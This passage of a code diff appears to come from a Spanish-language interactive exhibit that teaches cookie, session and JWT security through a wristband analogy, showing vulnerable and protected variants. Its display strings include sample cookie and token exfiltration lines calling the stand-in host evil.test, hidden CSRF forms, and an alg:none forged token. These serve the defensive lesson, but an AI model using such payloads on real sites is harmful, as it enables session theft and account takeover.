+      ? st("c", "s", T("Puerta sin guardia", "GET http:// (sin cifrar)"), "defense", T("Solo muestras la pulsera en puertas con guardia (HTTPS).", "Secure: la cookie no viaja por HTTP plano."), T("La pulsera se queda en tu muñeca.", "GET /perfil HTTP/1.1\n[Cookie omitida: Secure]"), { blocked: true, badge: "Secure activo" })
+      : st("c", "s", T("Pulsera a la vista", "Cookie: sid=9f8a7c (HTTP)"), "attack", T("Sin guardia, cualquiera ve tu pulsera al pasar.", "Sin Secure viaja en texto claro: se puede espiar."), T("Cualquiera en la red la lee.", "GET http://app.local/perfil\nCookie: sid=9f8a7c"), { g: "band" });
+    else s3 = (o.ss === "Strict" || o.ss === "Lax")
+      ? st("c", "s", T("Pedido de otro sitio", "POST desde sitio externo"), "defense", T("Solo muestras la pulsera en las puertas de este evento.", "SameSite frena el POST iniciado desde otro sitio."), T("La pulsera no sale de tu muñeca.", "POST /transferir HTTP/1.1\n[Cookie omitida: SameSite=" + o.ss + "]"), { blocked: true, badge: "SameSite=" + o.ss })
+      : st("c", "s", T("Pulsera + pedido ajeno", "POST + Cookie: sid=…"), "attack", T("Muestras la pulsera aunque te lo pida otro sitio.", "SameSite=None: riesgo de CSRF."), T("El navegador la manda sin preguntar.", "POST /transferir HTTP/1.1\nCookie: sid=9f8a7c"), { g: "band" });
+    return { actors: [X1, C, SV], steps: [s1, s2, s3] };
+  } };
+
+/* 5 · Atributos con/sin */
+const ATTRS = [["httponly", "HttpOnly"], ["secure", "Secure"], ["samesite", "SameSite"], ["domain", "Domain"], ["path", "Path"], ["maxage", "Max-Age"]];
+SCENES.s5 = { lab: "Cambiarás un atributo a la vez y observarás qué ataque deja de funcionar.",
+  variants: [{ k: "off", l: "Sin el atributo", cls: "vuln" }, { k: "on", l: "Con el atributo", cls: "prot" }],
+  controls: [{ id: "at", type: "select", label: "Atributo", def: "httponly", options: ATTRS }],
+  build: ({ v, o }) => {
+    const on = v === "on", a = o.at;
+    const give = (txt) => st("s", "c", T("Pulsera nueva", txt), "ok", T("El servidor entrega la pulsera.", "El servidor envía Set-Cookie."), T("Se entrega la pulsera.", "Set-Cookie: " + txt), { g: "band", hold: { c: H("valid", "Pulsera nº 9f8a", "sid=9f8a7c") } });
+    const D = {
+      httponly: !on ? [give("sid=9f8a7c; Path=/"),
+        st("x", "c", T("Copio la pulsera", "XSS: document.cookie"), "attack", T("El vendedor lee la pulsera a la vista.", "Un script inyectado lee document.cookie."), T("La pulsera se lee sin esfuerzo.", "> document.cookie\n\"sid=9f8a7c\"")),
+        st("c", "x", T("Pulsera copiada", "sid=9f8a7c robado"), "attack", T("El intruso ya tiene tu número.", "El script envía sid al atacante."), T("Ahora el intruso se hace pasar por ti.", "fetch('https://evil.test/?c=' + document.cookie)"), { hold: { x: H("attack", "Tiene sid=9f8a7c", "sid=9f8a7c robado") } })]
+        : [give("sid=9f8a7c; HttpOnly"),
+        st("x", "c", T("Copio la pulsera", "XSS: document.cookie"), "defense", T("La pulsera está sellada: no se puede leer.", "HttpOnly oculta la cookie al código JS."), T("El vendedor ve una muñeca vacía.", "> document.cookie\n\"\""), { blocked: true, badge: "HttpOnly activo" }),
+        hl(["x"], "defense", T("El intruso se queda con las manos vacías.", "El script no obtiene el identificador."), T("Sin número, no hay robo.", "document.cookie → \"\""), { hold: { x: H("defense", "Sin nada que robar", "Sin sid") } })],
+      secure: !on ? [give("sid=9f8a7c; Path=/"),
+        st("c", "s", T("Pulsera por HTTP", "Cookie por HTTP plano"), "attack", T("Muestras la pulsera en una puerta sin guardia.", "La cookie viaja sin cifrar."), T("Cualquiera en el pasillo la ve.", "GET http://app.local/perfil\nCookie: sid=9f8a7c"), { g: "band" }),
+        hl(["x"], "attack", T("El intruso anota tu número al pasar.", "Un espía en la red lee la cookie."), T("Sniffing en una Wi-Fi abierta.", "Capturado: Cookie: sid=9f8a7c"), { hold: { x: H("attack", "Ve sid en la red", "sid visible en red") } })]
+        : [give("sid=9f8a7c; Secure"),
+        st("c", "s", T("Pulsera por HTTP", "Cookie por HTTP plano"), "defense", T("Sin guardia (HTTPS), la pulsera no se muestra.", "Secure: no se envía por HTTP."), T("La pulsera se queda guardada.", "GET http://… [Cookie omitida]"), { blocked: true, badge: "Secure activo" }),
+        st("c", "s", T("Pulsera por HTTPS", "Cookie por HTTPS"), "ok", T("Con guardia, sí se muestra.", "Con TLS la cookie viaja cifrada."), T("Cifrada, nadie la lee.", "GET https://app.local/perfil\nCookie: sid=9f8a7c"), { g: "band" })],
+      samesite: !on ? [give("sid=9f8a7c; Path=/"),
+        st("x", "c", T("Página trampa", "Sitio malo: POST oculto"), "attack", T("Alguien te pide firmar un pedido que no escribiste.", "Un sitio externo prepara un POST oculto."), T("El formulario se envía solo.", "<form action=\"https://app.local/transferir\">")),
+        st("c", "s", T("Pulsera + pedido", "POST + Cookie: sid=…"), "attack", T("Llevas la pulsera puesta: el pedido parece tuyo.", "El navegador adjunta la cookie automáticamente."), T("La recepción cree que fuiste tú.", "POST /transferir HTTP/1.1\nCookie: sid=9f8a7c"), { g: "band" })]
+        : [give("sid=9f8a7c; SameSite=Lax"),
+        st("x", "c", T("Página trampa", "Sitio malo: POST oculto"), "attack", T("Alguien te pide firmar un pedido que no escribiste.", "Un sitio externo prepara un POST oculto."), T("El formulario se envía solo.", "<form action=\"https://app.local/transferir\">")),
+        st("c", "s", T("Pedido sin pulsera", "POST sin cookie (Lax)"), "defense", T("La pulsera solo se muestra en puertas de este evento.", "SameSite=Lax retiene la cookie en POST externo."), T("El pedido llega sin tu identidad.", "POST /transferir HTTP/1.1\n[Cookie omitida: SameSite=Lax]"), { blocked: true, badge: "SameSite activo" })],
+      domain: !on ? [give("sid=9f8a7c; Domain=ejemplo.com"),
+        st("x", "c", T("Subdominio hackeado", "evil.ejemplo.com"), "attack", T("Una puerta lateral del mismo edificio está comprometida.", "Un subdominio del sitio está en manos del atacante."), T("Misma empresa, otra puerta.", "Domain=ejemplo.com incluye subdominios")),
+        st("c", "x", T("La cookie le llega", "Cookie a evil.ejemplo.com"), "attack", T("La pulsera también sirve en la puerta lateral.", "El navegador la envía a todos los subdominios."), T("El subdominio la recibe o la pisa.", "Cookie: sid=9f8a7c → evil.ejemplo.com"), { hold: { x: H("attack", "Recibe sid", "Recibe sid=9f8a7c") } })]
+        : [give("__Host-sid=9f8a7c; Secure; Path=/"),
+        st("x", "c", T("Subdominio hackeado", "evil.ejemplo.com"), "attack", T("Una puerta lateral del mismo edificio está comprometida.", "Un subdominio del sitio está en manos del atacante."), T("Misma empresa, otra puerta.", "evil.ejemplo.com controlado por el atacante")),
+        st("c", "x", T("No se envía", "Cookie a evil.ejemplo.com"), "defense", T("La pulsera solo vale en la puerta principal.", "Sin Domain (host-only), no llega a subdominios."), T("El subdominio no recibe nada.", "[Cookie omitida: host-only]"), { blocked: true, badge: "Host-only activo" })],
+      path: !on ? [give("sid=9f8a7c; Path=/"),
+        st("c", "s", T("Pulsera en el baño", "GET /publico/ayuda + Cookie"), "attack", T("Muestras la pulsera hasta donde no hace falta.", "Con Path=/ se envía a cada ruta del sitio."), T("Más rutas, más superficie expuesta.", "GET /publico/ayuda HTTP/1.1\nCookie: sid=9f8a7c"), { g: "band" }),
+        hl(["s"], "attack", T("Cada puerta ve tu pulsera sin necesidad.", "Más rutas reciben la cookie de lo necesario."), T("Menor privilegio: acotar la ruta.", "Path=/ → superficie máxima"))]
+        : [give("sid=9f8a7c; Path=/app"),
+        st("c", "s", T("Pulsera en el baño", "GET /publico/ayuda"), "defense", T("Solo la muestras en la zona que la necesita.", "Path=/app: fuera de /app no se envía."), T("La pulsera se queda guardada.", "GET /publico/ayuda HTTP/1.1\n[Cookie omitida: Path=/app]"), { blocked: true, badge: "Path=/app activo" }),
+        st("c", "s", T("Pulsera en la sala", "GET /app/perfil + Cookie"), "ok", T("En la sala que la necesita, sí.", "Dentro de /app la cookie viaja normal."), T("Solo donde hace falta.", "GET /app/perfil HTTP/1.1\nCookie: sid=9f8a7c"), { g: "band" })],
+      maxage: !on ? [give("sid=9f8a7c; Path=/"),
+        st("x", "s", T("Pulsera de hace 30 días", "Cookie robada hace 30 días"), "attack", T("Una pulsera sin fecha de vencimiento sigue sirviendo.", "Sin Max-Age/Expires, la sesión no caduca sola."), T("Una cookie vieja aún abre la puerta.", "GET /perfil HTTP/1.1\nCookie: sid=9f8a7c"), { g: "band" }),
+        st("s", "x", T("Sigue viva", "200 OK · sesión vigente"), "attack", T("La recepción la acepta como si fuera de hoy.", "El servidor acepta una sesión eterna."), T("Ventana de riesgo infinita.", "HTTP/1.1 200 OK"))]
+        : [give("sid=9f8a7c; Max-Age=1800"),
+        st("x", "s", T("Pulsera de hace 30 días", "Cookie robada hace 30 días"), "defense", T("La pulsera caducó: ya no abre nada.", "Max-Age=1800: la cookie expiró."), T("La fecha de vencimiento la anula.", "[Cookie caducada: Max-Age]"), { blocked: true, badge: "Expirada · Max-Age" }),
+        st("s", "x", T("Rechazado", "401 Unauthorized"), "defense", T("La recepción pide identificarse otra vez.", "El servidor exige iniciar sesión de nuevo."), T("La ventana de riesgo es corta.", "HTTP/1.1 401 Unauthorized"))]
+    };
+    return { actors: [X, C, SV], steps: D[a] };
+  } };
+
+/* 6 · Por qué JWT */
+const AU = A("a", "server", "Taquilla VIP", "Auth Server", "Emite el pase", "firma el JWT");
+const AP = A("p", "server", "Guardia de sala", "API Pedidos", "Revisa el sello", "verifica la firma");
+SCENES.s6 = { lab: "Leerás un JWT real y verás que cada API lo verifica por su cuenta.", build: () => ({ actors: [C, AU, AP], steps: [
+  st("c", "a", T("Compro mi entrada", "POST /login"), "neutral", T("Ana compra su entrada en la taquilla.", "El cliente se autentica en el Auth Server."), T("Una sola vez, en la taquilla.", "POST /login HTTP/1.1\nuser=ana&pass=••••••")),
+  st("a", "c", T("Pase VIP sellado", "JWT firmado"), "ok", T("La taquilla entrega un pase con sello de agua.", "El Auth Server firma y entrega el token."), T("El pase lleva tus datos y un sello.", "{\"access_token\": \"eyJhbGciOi…\"}"), { g: "seal", hold: { c: H("valid", "Pase VIP + sello", "eyJhbGciOi…") } }),
+  st("c", "p", T("Muestro el pase", "Authorization: Bearer"), "ok", T("Ana enseña el pase al guardia de otra sala.", "El cliente envía el token a la API."), T("Sin volver a la taquilla.", "GET /pedidos HTTP/1.1\nAuthorization: Bearer eyJ…"), { g: "seal" }),
+  hl(["p"], "ok", T("El guardia mira el sello; no llama a la taquilla.", "La API verifica la firma localmente."), T("Cada API valida por su cuenta.", "verify(token, key) ✓"), { hold: { p: H("defense", "Sello válido ✓", "Firma válida ✓") } })
+] }) };
+
+/* 7 · Anatomía JWT (render propio) */
+const JW = { role: "admin", base: null, tok: 0 };
+SCENES.s7 = { lab: "Editarás el payload de un token y verás cómo el servidor lo rechaza.", variants: V_AP,
+  build: ({ v }) => ({ actors: [], steps: [
+    { n: 1, state: "ok", note: T("Un pase VIP real: datos visibles y sello de agua.", "Token emitido: header, payload y firma válidos."), card: T("El sello solo lo pone la taquilla.", "Authorization: Bearer <header>.<payload>.<firma>") },
+    v === "vuln"
+      ? { n: 2, state: "attack", note: T("El intruso reescribe el pase y borra el sello.", "El atacante pone alg: none, role: admin y quita la firma."), card: T("Sin sello, ¿lo aceptarán?", "{\"alg\":\"none\"} . {\"role\":\"admin\"} .") }
+      : { n: 2, state: "attack", note: T("El intruso cambia 'user' por 'admin', pero el sello no cuadra.", "El atacante cambia role a admin; la firma ya no coincide."), card: T("Cambió el texto, no el sello.", "payload.role: user → admin\nfirma: sin recalcular") },
+    v === "vuln"
+      ? { n: 3, state: "attack", note: T("El guardia no revisa sellos: deja pasar al intruso.", "Un servidor que acepta alg: none valida cualquier token."), card: T("Un guardia distraído arruina el sello.", "verify(token) → OK (¡sin firma!)") }
+      : { n: 3, state: "defense", note: T("El guardia compara el sello y rechaza el pase.", "El servidor recalcula la firma, no coincide y rechaza."), card: T("El sello delata el cambio.", "verify(token, algorithms=['HS256'])\n→ 401") }
+  ] }),
+  init(p) {
+    p.stage.innerHTML = `<div class="jwt"><div class="jwt-bar"></div><div class="jwt-panes">
+      <div class="jpane" style="border-top-color:var(--client)"><h4 style="color:var(--client-ink)"></h4><pre></pre></div>
+      <div class="jpane" style="border-top-color:var(--graphite)"><h4 style="color:var(--graphite)"></h4><pre></pre></div>
+      <div class="jpane" style="border-top-color:var(--valid)"><h4 style="color:var(--valid-ink)"></h4><pre></pre></div></div>
+      <div class="jwt-verdict"><span class="vbadge"></span><div style="display:flex;gap:.45rem;align-items:center;flex-wrap:wrap"><label>role <input type="text" value="admin" aria-label="role del atacante"></label><button type="button" class="btn-s" data-role="admin">role → admin</button><button type="button" class="btn-s" data-role="user">role → user</button></div></div></div>`;
+    const inp = p.stage.querySelector("input");
+    inp.addEventListener("input", e => { JW.role = e.target.value.trim() || "admin"; p.draw(false); });
+    p.stage.querySelectorAll("[data-role]").forEach(b => b.addEventListener("click", () => { JW.role = b.dataset.role; inp.value = JW.role; p.draw(false); }));
+  },
+  async render(p) {
+    const tok = ++JW.tok, step = p.steps[p.i].n, v = p.variant, m = p.mode;
+    const algNone = v === "vuln" && step >= 2;
+    const role = step === 1 ? "user" : JW.role;
+    const hdr = algNone ? { alg: "none", typ: "JWT" } : { alg: "HS256", typ: "JWT" };
+    const pay = { sub: "usr_4821", name: "Ana", role, exp: 1798680000 };
+    const hB = b64u(JSON.stringify(hdr)), pB = b64u(JSON.stringify(pay));
+    if (!JW.base) JW.base = await hmac(b64u(JSON.stringify({ alg: "HS256", typ: "JWT" })) + "." + b64u(JSON.stringify({ sub: "usr_4821", name: "Ana", role: "user", exp: 1798680000 })));
+    const expected = await hmac(hB + "." + pB);
+    if (tok !== JW.tok) return;
+    const sig = algNone ? "" : JW.base, valid = !algNone && expected === sig;
+    const root = p.stage, bar = root.querySelector(".jwt-bar");
+    bar.innerHTML = `<span class="jh">${hB}</span><span class="jd">.</span><span class="jp">${pB}</span><span class="jd">.</span><span class="js ${valid ? "" : "bad"}">${algNone ? "(sin firma)" : sig}</span>`;
+    const titles = m === "a" ? ["Etiqueta del pase", "Datos del pase (los lee cualquiera)", "Sello de agua"] : ["Header · algoritmo", "Payload · claims (visibles)", "Signature · HMAC-SHA256"];
+    const panes = root.querySelectorAll(".jpane");
+    panes[0].querySelector("h4").textContent = titles[0]; panes[1].querySelector("h4").textContent = titles[1]; panes[2].querySelector("h4").textContent = titles[2];
+    panes[0].querySelector("pre").textContent = `{ "alg": "${hdr.alg}",\n  "typ": "JWT" }`;
+    panes[1].querySelector("pre").textContent = `{\n "sub": "usr_4821", "name": "Ana",\n "role": "${role}", "exp": 1798680000\n}`;
+    panes[2].querySelector("pre").textContent = algNone ? "(vacía)" : valid ? "coincide con\nHMAC(h.p, secreto)" : "recibida: " + sig.slice(0, 12) + "…\nesperada: " + expected.slice(0, 12) + "…";
+    const vb = root.querySelector(".vbadge");
+    const shield = '<svg width="14" height="14" viewBox="0 0 14 14"><path d="M7 1l5 2v4c0 3-2 5-5 6-3-1-5-3-5-6V3z" fill="currentColor"/></svg>';
+    if (valid) { vb.className = "vbadge ok"; vb.textContent = "Firma válida"; }
+    else if (step === 3 && !algNone) { vb.className = "vbadge def"; vb.innerHTML = shield + "Servidor rechaza el token"; }
+    else if (step === 3) { vb.className = "vbadge bad"; vb.textContent = "Servidor ACEPTA el token (riesgo)"; }
+    else { vb.className = "vbadge bad"; vb.textContent = algNone ? "alg: none · sin firma" : "Firma rota: el payload cambió"; }
+  } };
+function b64u(s) { const b = new TextEncoder().encode(s); let r = ""; b.forEach(x => r += String.fromCharCode(x)); return btoa(r).replace(/\+/g, "-").replace(/\//g, "_").replace(/=+$/, ""); }
+async function hmac(data) {
+  if (window.crypto && crypto.subtle) {
+    try {
+      const k = await crypto.subtle.importKey("raw", new TextEncoder().encode("secreto-demo-expo-2026-largo"), { name: "HMAC", hash: "SHA-256" }, false, ["sign"]);
+      const s = new Uint8Array(await crypto.subtle.sign("HMAC", k, new TextEncoder().encode(data)));
+      let r = ""; s.forEach(x => r += String.fromCharCode(x)); return btoa(r).replace(/\+/g, "-").replace(/\//g, "_").replace(/=+$/, "");
+    } catch (e) { /* fallback */ }
+  }
+  let h = 2166136261; for (const c of data) { h ^= c.charCodeAt(0); h = Math.imul(h, 16777619); } return b64u("demo" + (h >>> 0).toString(16) + data.length);
+}
+
+/* 8 · HS256 vs RS256 */
+const AU2 = A("a", "server", "Oficina", "Auth Server", "Fabrica los sellos", "emite tokens");
+const AP2 = A("p", "server", "Guardia", "API externa", "Revisa sellos", "verifica tokens");
+SCENES.s8 = { lab: "Compararás qué puede hacer una API comprometida con cada tipo de llave.",
+  variants: [{ k: "hs", l: "HS256 · secreto compartido", cls: "neutral" }, { k: "rs", l: "RS256 · privada + pública", cls: "prot" }],
+  build: ({ v }) => v === "hs" ? { actors: [AU2, AP2, X], steps: [
+    st("a", "p", T("Copia de la llave K", "Secreto K compartido"), "neutral", T("La oficina da una copia de la llave maestra a cada guardia.", "HS256: el mismo secreto firma y verifica."), T("Una llave sirve para todo.", "HS256(header.payload, K)"), { hold: { a: H("neutral", "Llave maestra K", "Secreto K"), p: H("neutral", "Copia de K", "Secreto K") } }),
+    st("x", "p", T("Roba la llave", "Compromete la API"), "attack", T("Un intruso convence al guardia y se queda con la llave.", "El atacante compromete una API y extrae K."), T("Cae un guardia y cae la llave.", "API comprometida → K expuesto"), { hold: { x: H("attack", "Tiene la llave K", "Obtiene secreto K") } }),
+    st("x", "p", T("Pase VIP falso", "Forja token admin"), "attack", T("Con la llave maestra fabrica pases perfectos.", "Con K puede firmar tokens de administrador."), T("Sellos falsos pero válidos.", "sign({role:'admin'}, K) → válido"), { g: "seal", hold: { p: H("attack", "Acepta pase falso", "Acepta token falso") } })
+  ] } : { actors: [AU2, AP2, X], steps: [
+    st("a", "p", T("Molde del sello", "Llave pública (JWKS)"), "neutral", T("La oficina reparte solo un molde para verificar sellos.", "RS256: la llave pública solo verifica."), T("El molde comprueba, no fabrica.", "GET /.well-known/jwks.json"), { hold: { a: H("valid", "Sello privado", "Llave privada"), p: H("defense", "Molde del sello", "Llave pública") } }),
+    st("x", "p", T("Roba el molde", "Compromete la API"), "attack", T("El intruso convence al guardia y se lleva el molde.", "El atacante compromete la API y extrae la pública."), T("Solo consigue el molde.", "API comprometida → llave pública"), { hold: { x: H("neutral", "Solo ve el molde", "Solo llave pública") } }),
+    st("x", "p", T("Forja token admin", "Forjar token"), "defense", T("Con el molde puede mirar sellos, no crearlos.", "La llave pública no puede firmar."), T("Sin sello privado no hay pase falso.", "sign() requiere la llave privada"), { blocked: true, badge: "Firma RS256 activa" })
+  ] } };
+
+/* 9 · localStorage vs cookie HttpOnly */
+SCENES.s9 = { lab: "Intentarás leer el token desde la consola y verás qué almacenamiento lo expone.",
+  variants: [{ k: "ls", l: "localStorage", cls: "vuln" }, { k: "ck", l: "Cookie HttpOnly", cls: "prot" }],
+  build: ({ v }) => ({ actors: [SV, C, X], steps: v === "ls" ? [
+    st("s", "c", T("Pase VIP", "JWT en la respuesta"), "ok", T("Ana guarda su pase en el bolsillo del abrigo.", "La app guarda el JWT en localStorage."), T("Cómodo, pero a la vista de todo código.", "localStorage.setItem('token', jwt)"), { g: "seal", hold: { c: H("valid", "Pase en el bolsillo", "localStorage: eyJ…") } }),
+    st("x", "c", T("Meto la mano", "XSS: getItem('token')"), "attack", T("Un carterista mete la mano en el bolsillo.", "Un script inyectado lee localStorage."), T("Cualquier script de la página puede.", "localStorage.getItem('token')")),
+    st("c", "x", T("Pase robado", "JWT exfiltrado"), "attack", T("El carterista se lleva el pase completo.", "El script envía el JWT al atacante."), T("Ahora el pase es suyo.", "fetch('https://evil.test/?t=' + token)"), { g: "seal", hold: { x: H("attack", "Tiene tu pase", "JWT robado") } })
+  ] : [
+    st("s", "c", T("Pase en cajita", "Set-Cookie: jwt; HttpOnly"), "ok", T("Ana guarda su pase en una cajita sellada.", "El JWT va en una cookie HttpOnly + Secure + SameSite."), T("La cajita solo la abre el navegador.", "Set-Cookie: jwt=eyJ…; HttpOnly; Secure; SameSite=Lax"), { g: "seal", hold: { c: H("valid", "Pase en la cajita", "Cookie HttpOnly: jwt") } }),
+    st("x", "c", T("Meto la mano", "XSS: document.cookie"), "defense", T("El carterista no puede abrir la cajita.", "JavaScript no puede leer una cookie HttpOnly."), T("El script ve una cajita cerrada.", "> document.cookie\n\"\""), { blocked: true, badge: "HttpOnly activo" }),
+    hl(["c"], "defense", T("El pase está a salvo; ahora cuida los pedidos ajenos (CSRF).", "Protegido del robo por XSS; falta defensa CSRF con SameSite."), T("Un candado nuevo trae una tarea nueva.", "SameSite=Lax + token CSRF"), { hold: { c: H("defense", "Seguro frente a XSS", "Seguro frente a XSS") } })
+  ] }) };
+
+/* 10 · Decisión cookie opaca / JWT */
+SCENES.s10 = { lab: "Compararás cerrar sesión con cookie opaca frente a un JWT aún vigente.",
+  variants: [{ k: "A", l: "Caso A · app web / banca", cls: "neutral" }, { k: "B", l: "Caso B · APIs / SSO", cls: "neutral" }],
+  build: ({ v }) => ({ actors: [C, SV, X], steps: v === "A" ? [
+    st("c", "s", T("Cierro sesión", "POST /logout"), "neutral", T("Ana se va y la recepción tacha su ticket del libro.", "Cierre de sesión (o bloqueo del usuario)."), T("Un solo gesto en el servidor.", "POST /logout HTTP/1.1\nCookie: sid=9f8a7c")),
+    hl(["s"], "ok", T("El ticket 9f8a deja de existir en el libro.", "El servidor borra la sesión de Redis."), T("Revocar = borrar una fila.", "redis.del('9f8a7c')"), { hold: { s: H("defense", "Ticket tachado", "Redis: DEL 9f8a") } }),
+    st("x", "s", T("Ticket viejo 9f8a", "Cookie vieja: sid=9f8a7c"), "defense", T("Un ticket tachado ya no abre ninguna puerta.", "La sesión revocada se rechaza al instante."), T("Efecto inmediato.", "HTTP/1.1 401 Unauthorized"), { blocked: true, badge: "Revocada al instante" })
+  ] : [
+    st("c", "s", T("Pase de 10 minutos", "Bearer token (exp 10 min)"), "ok", T("El pase VIP vale hasta las 5 pm y se revisa solo.", "El JWT lleva su propia fecha de vencimiento."), T("Sin libro central.", "Authorization: Bearer eyJ…\nexp: +10 min"), { g: "seal" }),
+    hl(["s"], "ok", T("El guardia valida el sello sin consultar a nadie.", "La API verifica la firma y exp sin Redis."), T("Escala sin estado compartido.", "verify(token) ✓ · exp válido"), { hold: { s: H("defense", "Sello y fecha ✓", "Firma y exp ✓") } }),
+    st("x", "s", T("Pase robado, vigente", "Token robado (aún vigente)"), "attack", T("Si roban el pase, sirve hasta que venza: por eso dura poco.", "Sin revocación, vale hasta exp: usa exp corto y refresh."), T("Vida corta = ventana corta.", "200 OK hasta que exp expire"), { g: "seal" })
+  ] }) };
+
+/* 11 · Robo XSS */
+SCENES.s11 = { lab: "Verás document.cookie vacío al activar HttpOnly en la cookie de sesión.", variants: V_AP,
+  build: ({ v }) => ({ actors: [SV, C, X], steps: v === "vuln" ? [
+    st("s", "c", T("Pulsera nueva", "Set-Cookie: sid=7741"), "attack", T("Te dan la pulsera, pero sin sello ni guardia.", "El servidor entrega la cookie sin HttpOnly ni Secure."), T("Una pulsera sin protección.", "Set-Cookie: sid=7741; Path=/"), { g: "band", hold: { c: H("valid", "Pulsera nº 7741", "sid=7741") } }),
+    st("x", "c", T("Script malicioso", "Inyecta <script> (XSS)"), "attack", T("Un vendedor ambulante se cuela en tu página.", "Una falla XSS ejecuta código del atacante."), T("El código corre dentro de tu sesión.", "<script>…<\/script> en app.local")),
+    st("c", "x", T("Pulsera copiada", "sid=7741 exfiltrado"), "attack", T("Lee tu pulsera y se la manda al intruso.", "document.cookie expone sid y el script lo envía fuera."), T("Sin Secure, también se ve en la red.", "fetch('https://evil.test/?c=' + document.cookie)"), { g: "band", hold: { x: H("attack", "Copió tu nº 7741", "sid=7741 robado") } }),
+    st("x", "s", T("Entro como tú", "GET /admin + sid=7741"), "attack", T("El intruso muestra tu pulsera y entra.", "El atacante suplanta tu sesión."), T("Suplantación completa.", "GET /admin HTTP/1.1\nCookie: sid=7741 → 200 OK"), { g: "band" })
+  ] : [
+    st("s", "c", T("Pulsera sellada", "Set-Cookie: sid; HttpOnly; Secure"), "ok", T("Te dan la pulsera sellada y solo para puertas con guardia.", "La cookie va con HttpOnly y Secure."), T("Sellada y solo por HTTPS.", "Set-Cookie: sid=7741; HttpOnly; Secure; SameSite=Lax"), { g: "band", hold: { c: H("valid", "Pulsera sellada", "sid=7741 · HttpOnly") } }),
+    st("x", "c", T("Script malicioso", "Inyecta <script> (XSS)"), "attack", T("El vendedor ambulante se cuela igual en tu página.", "El XSS ocurre igual: HttpOnly no lo evita."), T("Defensa en capas: arregla el XSS también.", "<script>…<\/script> en app.local")),
+    st("c", "x", T("Lectura bloqueada", "document.cookie = \"\""), "defense", T("No puede leer la pulsera sellada.", "El navegador oculta la cookie HttpOnly."), T("Nada que copiar.", "> document.cookie\n\"\""), { blocked: true, badge: "HttpOnly activo", hold: { x: H("defense", "Sin nada que robar", "Sin sid") } }),
+    st("x", "s", T("Entro como tú", "GET /admin (sin sid)"), "defense", T("Sin pulsera, la recepción no lo deja pasar.", "Sin sid no hay suplantación por robo."), T("Robo mitigado.", "HTTP/1.1 401 Unauthorized"), { blocked: true, badge: "Sin sesión robada" })
+  ] }) };
+
+/* 12 · Session Fixation */
+SCENES.s12 = { lab: "Verás si el ID de sesión cambia o no después de iniciar sesión.", variants: V_AP,
+  build: ({ v }) => ({ actors: [X, C, SV], steps: v === "vuln" ? [
+    st("x", "c", T("Pulsera ya anotada", "Fija sid=FIX9"), "attack", T("El intruso te da una pulsera cuyo número ya anotó.", "El atacante te entrega un Session ID conocido."), T("Tú no lo notas.", "https://app.local/?sid=FIX9"), { g: "band", hold: { c: H("attack", "Pulsera nº FIX9", "sid=FIX9"), x: H("attack", "Anotó FIX9", "Conoce FIX9") } }),
+    st("c", "s", T("Entro con mi pulsera", "POST /login + sid=FIX9"), "neutral", T("Entras al evento con esa pulsera.", "Inicias sesión sin saber que el ID es de otro."), T("Credenciales correctas, ID viejo.", "POST /login HTTP/1.1\nCookie: sid=FIX9"), { g: "band" }),
+    st("s", "c", T("Misma pulsera", "Mantiene sid=FIX9"), "attack", T("La recepción valida tu entrada pero no cambia la pulsera.", "El servidor autentica FIX9 sin regenerar el ID."), T("FIX9 ahora es una sesión iniciada.", "SessionStore['FIX9'] = {user: 'ana'}"), { hold: { s: H("attack", "FIX9 → Ana (viva)", "FIX9 autenticado") } }),
+    st("x", "s", T("Uso FIX9", "GET /perfil + sid=FIX9"), "attack", T("El intruso muestra la pulsera que ya conocía y entra.", "El atacante usa FIX9 y entra como tú."), T("Sesión heredada sin tu clave.", "GET /perfil HTTP/1.1\nCookie: sid=FIX9 → 200 OK"), { g: "band" })
+  ] : [
+    st("x", "c", T("Pulsera ya anotada", "Fija sid=FIX9"), "attack", T("El intruso intenta darte una pulsera ya anotada.", "El atacante intenta fijar un Session ID conocido."), T("El intento ocurre igual.", "https://app.local/?sid=FIX9"), { g: "band", hold: { c: H("attack", "Pulsera nº FIX9", "sid=FIX9"), x: H("attack", "Anotó FIX9", "Conoce FIX9") } }),
+    st("c", "s", T("Entro con mi pulsera", "POST /login + sid=FIX9"), "neutral", T("Entras al evento con esa pulsera.", "Inicias sesión con el ID previo."), T("Credenciales correctas.", "POST /login HTTP/1.1\nCookie: sid=FIX9"), { g: "band" }),
+    st("s", "c", T("Pulsera nueva NEW8", "Set-Cookie: sid=NEW8"), "defense", T("La recepción rompe la vieja y te da una pulsera nueva.", "El servidor destruye FIX9 y emite un ID nuevo."), T("Regenerar el ID al iniciar sesión.", "delete store['FIX9']\nSet-Cookie: sid=NEW8; HttpOnly; Secure"), { g: "band", hold: { c: H("valid", "Pulsera nº NEW8", "sid=NEW8"), s: H("defense", "FIX9 destruido", "FIX9 invalidado") } }),
+    st("x", "s", T("Uso FIX9", "GET /perfil + sid=FIX9"), "defense", T("La pulsera que anotó ya no vale.", "El ID fijado quedó invalidado."), T("Anotar el número no sirve.", "HTTP/1.1 401 Unauthorized"), { blocked: true, badge: "ID regenerado" })
+  ] }) };
+
+/* 13 · CSRF */
+const SITE = A("x", "attacker", "Sitio trampa", "sitio-malo.test", "Te pide firmar", "página del atacante");
+SCENES.s13 = { lab: "Enviarás un POST desde otro sitio y verás si viaja la cookie.", variants: V_AP,
+  build: ({ v }) => ({ actors: [SITE, C, SV], steps: v === "vuln" ? [
+    st("s", "c", T("Pulsera puesta", "Sesión activa: sid=5501"), "ok", T("Ana ya trae su pulsera puesta en el evento.", "Ana tiene sesión abierta en app.local."), T("Cookie sin SameSite ni token CSRF.", "Set-Cookie: sid=5501; Path=/"), { g: "band", hold: { c: H("valid", "Pulsera puesta", "sid=5501") } }),
+    st("x", "c", T("Firma este pedido", "POST oculto a app.local"), "attack", T("Alguien la engaña para que firme un pedido.", "Otra pestaña dispara un formulario oculto."), T("Ana no ve nada raro.", "<form action=\"https://app.local/transferir\" method=\"POST\">")),
+    st("c", "s", T("Pedido + pulsera", "POST /transferir + Cookie"), "attack", T("La pulsera puesta hace creer que Ana lo pidió.", "El navegador adjunta la cookie automáticamente."), T("El navegador es demasiado servicial.", "POST /transferir HTTP/1.1\nCookie: sid=5501"), { g: "band" }),
+    st("s", "c", T("Pedido hecho", "200 OK · transferido"), "attack", T("La recepción ejecuta el pedido.", "El servidor no distingue la petición forjada."), T("Acción hecha en nombre de Ana.", "HTTP/1.1 200 OK"), { hold: { s: H("attack", "Transfirió dinero", "Estado modificado") } })
+  ] : [
